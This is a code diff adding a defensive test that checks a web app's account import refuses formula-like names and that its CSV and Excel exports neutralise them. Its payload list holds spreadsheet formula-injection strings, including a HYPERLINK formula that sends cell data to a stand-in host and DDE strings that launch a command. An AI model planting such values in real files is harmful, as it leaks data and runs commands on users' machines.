@@ -13,7 +13,35 @@ export async function phase6(base, dbPath, S) {
   await c2SignIn(t, base, dbPath, S, rw);
   await mfaSuperAdmin(t, base, dbPath, S, rw);
   await h6Headers(t, base, S);
+  await h3Formulas(t, base, dbPath, S, rw);
   return t.save();
+}
+
+// ---------------------------------------------------------------- H3: spreadsheet formula injection
+async function h3Formulas(t, base, dbPath, S, rw) {
+  const A = "H3 formulas";
+  const admin = await Client.login(base, S.victim.emails.admin);
+  const tid = S.victim.tenantId;
+  const payloads = ["=HYPERLINK(\"http://evil.example/?x=\"&A1,\"Open\")", "+1+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "@SUM(1+1)", "\t=1+1", "=1+1"];
+  let r = await admin.action("importAccountsAction", [{ fileName: "h3.csv", blankClears: false, rows: [...payloads.map((p) => ({ name: p, metrics: {} })), { name: "H3 Plus + Partners", metrics: {} }, { name: "H3 Child Co", parentName: null, childSegment: "=1+2", metrics: {} }] }]);
+  const errs = r.result?.errors ?? [];
+  t.check(A, "import refuses every account name that starts like a formula, with a clear reason per row", r.result?.created === 1 && errs.filter((e) => /spreadsheet apps would run it as a formula/.test(e)).length === payloads.length + 1, `${r.result?.created} created; ${errs[0]}`);
+  t.check(A, "normal names with + or - inside them still import", q(dbPath, "SELECT 1 FROM accounts WHERE tenant_id = ? AND name = 'H3 Plus + Partners'", tid).length === 1);
+  r = await admin.action("saveAccountAction", [null, null, fd({ name: "=1+1" })]);
+  t.check(A, "the account form refuses a formula-looking name too", /formula/.test(r.result?.error ?? ""), JSON.stringify(r.result));
+
+  // older data (typed before this fix) must still export safely
+  rw((d) => { for (const p of payloads) d.prepare("INSERT OR IGNORE INTO accounts (tenant_id, name) VALUES (?, ?)").run(tid, "Legacy " + p).lastInsertRowid; d.prepare("INSERT INTO accounts (tenant_id, name) VALUES (?, ?)").run(tid, payloads[0]); });
+  rw((d) => d.prepare("UPDATE accounts SET name = ? WHERE tenant_id = ? AND name = ?").run(payloads[1], tid, "Legacy " + payloads[1]));
+  const csv = (await admin.get("/api/digest/export?format=csv")).text;
+  const cells = csv.split(/\r?\n/).flatMap((line) => line.match(/("([^"]|"")*"|[^,]*)/g) ?? []).map((c) => c.replace(/^"|"$/g, "").replace(/""/g, "\""));
+  const live = cells.filter((c) => /^[=+\-@\t\r]/.test(c));
+  const neutral = cells.filter((c) => c === "'" + payloads[0] || c === "'" + payloads[1]);
+  t.check(A, "digest CSV: no cell starts with = + - @ (formula text gets a leading apostrophe)", live.length === 0 && neutral.length >= 1, live.length ? `live: ${JSON.stringify(live[0])}` : `${neutral.length} neutralised cells`);
+  const x = (await import("./lib.mjs")).XLSX.read((await admin.get("/api/accounts/export")).body);
+  const xc = Object.entries(x.Sheets.Accounts).filter(([k, c]) => !k.startsWith("!") && payloads.includes(c.v));
+  t.check(A, "Excel export keeps such names as plain text cells (never formulas)", xc.length >= 1 && xc.every(([, c]) => c.t === "s" && !c.f), `${xc.length} cells`);
+  rw((d) => d.prepare("DELETE FROM accounts WHERE tenant_id = ? AND (name IN (" + payloads.map(() => "?").join(",") + ") OR name LIKE 'Legacy %')").run(tid, ...payloads));
 }
 
 // ---------------------------------------------------------------- H6: browser security headers
